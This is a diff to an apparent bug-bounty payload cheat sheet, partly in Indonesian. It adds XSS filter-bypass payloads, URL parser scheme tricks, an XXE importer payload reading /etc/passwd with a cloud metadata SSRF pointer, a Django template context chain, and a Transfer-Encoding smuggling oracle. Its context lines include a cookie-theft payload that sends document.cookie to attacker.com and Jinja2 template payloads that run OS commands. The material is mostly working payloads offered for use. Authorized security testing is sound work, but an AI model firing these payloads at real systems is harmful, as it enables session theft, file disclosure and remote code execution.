@@ -24,6 +24,37 @@ Payloads, bypass tables, wordlists, and submission rules.
 javascript:alert(document.domain)
 ```
 
+### Payload Splitting & URL Parser Quirk
+
+```javascript
+// Nested script — filter strips <script> once, parser reassembles
+<scr<script>ipt>alert(1)</script>
+
+// Event attribute concat — filter looks for "javascript:" whole
+<svg onload='jav'+'ascript:alert(1)'></svg>
+
+// Entity encoding — filter matches raw, browser decodes
+<svg/onload=&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;:alert(1)>
+
+// HTML comment interleave
+<script>/*<script>*/alert(1)//</script>
+
+// Dynamic DOM sink
+<input id=x value="alert(1)"><script>eval(document.getElementById('x').value)</script>
+
+// Non-special scheme → sanitizer .pathname strips one scheme, reveals next
+?next=lol:javascript:alert(1)
+?next=lol:data:text/html,<script>alert(1)</script>
+
+// WAF tokens blocked: split data: and hex-escape <
+a='\x3c'; b='dat';
+a+'script src='+b+'a:text/javascript;base64,<B64>'+a+'/script\x3e'
+```
+
+- `new URL("lol:javascript:alert(1)", base).pathname` → `javascript:alert(1)`.
+- Carrier `window.name` untuk parameter yang hanya boleh `lol:javascript:name`.
+- Detail: `hunt-dom` Phase 7, `hunt-parser-bypass` §3b.
+
 ### Cookie Theft (proof of impact)
 ```javascript
 <script>document.location='https://attacker.com/c?c='+document.cookie</script>
@@ -230,6 +261,21 @@ SeLeCt * FrOm uSeRs                -- case variation
 ### XXE via DOCX/SVG/PDF Upload
 - SVG: `<image href="file:///etc/passwd" />`
 - DOCX: malicious XML in `word/document.xml` with external entity
+
+### XXE via XML Importer (translation/config/Office)
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE resources [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<resources><string name="test_key">&xxe;</string></resources>
+```
+
+- Importer: Android XML, XLIFF, `.resx`, stringsdict, DOCX.
+- `http://169.254.169.254/latest/meta-data/` untuk SSRF.
+- Blind: entity ke collaborator; error-based jika output tidak terlihat.
+- Pola nyata: Tolgee CVE-2026-32251 (6 parser tanpa hardening).
 
 ---
 
@@ -535,12 +581,21 @@ ${7*7}         → 49 = Freemarker / Velocity / Thymeleaf / Smarty / Mako
 
 ### RCE Payloads by Engine
 
-**Jinja2 (Python/Flask/Django):**
+**Jinja2 (Python/Flask):**
 ```python
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 {{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
 {{''.__class__.__mro__[1].__subclasses__()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}
 ```
+
+**Django (Python) — jangan tertukar dengan Jinja2:**
+```django
+{{ 6|add:7 }}                 → 13
+{% if 1 %}YES{% endif %}      → YES
+{{ form.renderer.engine.engine.dirs.0.iterdir.gi_frame.f_globals.sys.modules }}
+```
+Django tidak mendukung `*`; pakai `|add`. Rantai context (Path → sys.modules →
+gc → eval) ada di `hunt-python-web` §3.
 
 **Twig (PHP/Symfony):**
 ```php
@@ -643,6 +698,20 @@ SMUGGLED
 
 
 ```
+
+### TE Case-Sensitivity (h3/Nuxt CVE-2026-23527)
+
+```http
+# Case-insensitive comparison is mandatory; h3 used .includes("chunked")
+Transfer-Encoding: ChunKed
+Transfer-Encoding: Chunked
+Transfer-Encoding: CHUNKED
+Transfer-Encoding: chunKed
+```
+
+Oracle: omit the terminating `0\r\n\r\n`. A correct server waits (hang);
+a case-bug server responds 200 immediately and leaves the body to be parsed
+as the next request.
 
 ### TE.TE — Both support Transfer-Encoding, obfuscate to disable one
 ```http
